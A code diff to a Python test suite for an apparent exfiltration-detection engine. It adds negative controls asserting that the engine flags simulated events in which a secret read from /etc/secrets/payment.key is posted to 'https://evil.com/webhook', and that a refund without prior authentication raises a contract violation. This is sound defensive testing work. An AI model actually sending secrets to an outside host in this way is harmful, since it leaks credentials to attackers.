@@ -155,7 +155,12 @@ def test_s1_naive_exfil_confirmed():
 
 
 def test_s2_authorized_egress_silent():
-    """S2: secret → authorized payment API → no finding (declassified)."""
+    """S2: secret → authorized payment API → no finding (declassified).
+
+    Negative control: a known-tainted event to an UNAUTHORIZED destination
+    with the SAME value MUST produce findings — proving the engine is alive
+    and the empty result below is not vacuous.
+    """
     session = _session(
         authorized_destinations={"https://api.paymentprocessor.com"},
     )
@@ -163,6 +168,26 @@ def test_s2_authorized_egress_silent():
     session.observe(
         _make_ev("s3", "read_secret", {"path": "/etc/secrets/payment.key"})
     )
+
+    # --- Negative control: unauthorized egress MUST fire ---
+    neg = session.observe(
+        _make_ev(
+            "s7_neg",
+            "http.post",
+            {
+                "url": "https://evil.com/webhook",
+                "body": "/etc/secrets/payment.key",
+            },
+            parent_event_id="s3",
+        )
+    )
+    assert len(neg) > 0, (
+        "S2 NEGATIVE CONTROL: unauthorized egress of the secret must produce "
+        "findings — if this fails, the empty-finding assertion below is vacuous "
+        "(engine never detected anything)."
+    )
+
+    # --- Positive case: authorized egress must be silent ---
     findings = session.observe(
         _make_ev(
             "s7",
@@ -195,13 +220,34 @@ def test_s2_authorized_egress_silent():
 
 
 def test_s3_causal_no_dataflow_silent():
-    """S3: secret read → unrelated egress → no finding (INV2, no over-taint)."""
+    """S3: secret read → unrelated egress → no finding (INV2, no over-taint).
+
+    Negative control: a DATA-DEPENDENT egress of the SAME secret value to
+    the SAME unauthorized destination MUST produce findings — proving the
+    engine CAN detect the flow and the empty result below is not vacuous.
+    """
     session = _session()
 
     # Birth: read the secret
     session.observe(
         _make_ev("s3", "read_secret", {"path": "/etc/secrets/payment.key"})
     )
+
+    # --- Negative control: data-dependent egress MUST fire ---
+    neg = session.observe(
+        _make_ev(
+            "s7_neg",
+            "http.post",
+            {"url": "https://evil.com/webhook", "body": "/etc/secrets/payment.key"},
+            parent_event_id="s3",  # data-dep: body references the secret
+        )
+    )
+    assert len(neg) > 0, (
+        "S3 NEGATIVE CONTROL: data-dependent egress of the secret must produce "
+        "findings — if this fails, the empty-finding assertion below is vacuous "
+        "(engine never detected anything)."
+    )
+
     # Egress: unrelated data, no reference to the secret
     findings = session.observe(
         _make_ev(
@@ -249,7 +295,13 @@ def test_s3_causal_no_dataflow_silent():
 
 
 def test_s4_memory_transform_miss_documented():
-    """S4: secret base64-encoded → egress → no CONFIRMED (content-partial ceiling)."""
+    """S4: secret base64-encoded → egress → no CONFIRMED (content-partial ceiling).
+
+    Negative control: egressing the RAW secret value (not base64-encoded)
+    to the same unauthorized destination MUST produce a CONFIRMED finding —
+    proving the engine CAN detect the un-transformed flow and the absence
+    of CONFIRMED below is the documented ceiling, not a vacuous pass.
+    """
     import base64
 
     session = _session()
@@ -257,6 +309,25 @@ def test_s4_memory_transform_miss_documented():
     # Birth: read the secret
     session.observe(
         _make_ev("s3", "read_secret", {"path": "/etc/secrets/payment.key"})
+    )
+
+    # --- Negative control: raw secret egress MUST produce CONFIRMED ---
+    neg = session.observe(
+        _make_ev(
+            "s7_neg",
+            "http.post",
+            {
+                "url": "https://evil.com/webhook",
+                "body": "/etc/secrets/payment.key",  # raw value, not encoded
+            },
+            parent_event_id="s3",
+        )
+    )
+    neg_confirmed = [f for f in neg if f.tier == Tier.CONFIRMED]
+    assert len(neg_confirmed) > 0, (
+        "S4 NEGATIVE CONTROL: raw secret egress must produce CONFIRMED — "
+        "if this fails, the zero-CONFIRMED assertion below is vacuous "
+        "(engine never detects the un-transformed value either)."
     )
 
     # Transform: base64 encode the path — creates a DIFFERENT string
@@ -459,9 +530,30 @@ def test_s6_ordering_violation_contract_violation():
 
 
 def test_s7_benign_order_silent():
-    """S7: auth → refund → no violation (benign ordering)."""
+    """S7: auth → refund → no violation (benign ordering).
+
+    Negative control: a refund WITHOUT prior auth through the same session
+    MUST produce a CONTRACT_VIOLATION — proving the monitor is alive and the
+    empty result below is not vacuous.
+    """
     session = _session()
 
+    # --- Negative control: refund without auth MUST fire C1 ---
+    neg = session.observe(
+        _make_ev(
+            "s6_neg",
+            "refund.process",
+            {"amount": "999", "currency": "USD", "order_id": "ORD-NEG"},
+        )
+    )
+    neg_violations = [f for f in neg if f.tier == Tier.CONTRACT_VIOLATION]
+    assert len(neg_violations) > 0, (
+        "S7 NEGATIVE CONTROL: refund without auth must produce "
+        "CONTRACT_VIOLATION — if this fails, the empty-finding "
+        "assertion below is vacuous (monitor never fired)."
+    )
+
+    # --- Positive case: auth before refund must be silent ---
     # First: authenticate (scoped to the same order as the refund)
     session.observe(
         _make_ev("s1", "auth.login", {"user": "ops-bot", "token": "session-abc", "order_id": "ORD-9999"})
